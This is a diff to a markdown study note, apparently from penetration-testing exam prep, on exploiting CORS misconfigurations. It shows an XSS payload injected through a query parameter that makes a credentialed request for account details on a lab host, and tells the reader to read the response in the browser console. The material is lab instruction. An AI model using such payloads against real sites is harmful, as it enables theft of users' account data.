@@ -138,12 +138,15 @@ https://trusted-origin.example.com/?xss=<script>CORS-ATTACK-PAYLOAD</script>
 
 Sometimes, the payloads does not pop up via XSS. You should also get the response from the console.
 
+```
 https://trusted-origin.example.com/?xss=<script>var req = new XMLHttpRequest(); req.open('get','https://acb01fc81f8f9958806a0dee004900a5.web-security-academy.net/accountDetails',true); req.withCredentials = true; req.send();</script>
+```
 
-Go to Console and ask for:
+Go to the Console and ask for:
 
 `req.reponse`
 
+![Console](https://github.com/enderphan94/Pre-OSWE/blob/master/images/Screen%20Shot%202020-05-07%20at%2016.01.37.png)
 ### Vulnerable Example: Wildcard Origin `*` without Credentials
 
 If the server responds with a wildcard origin `*`, the browser does never send
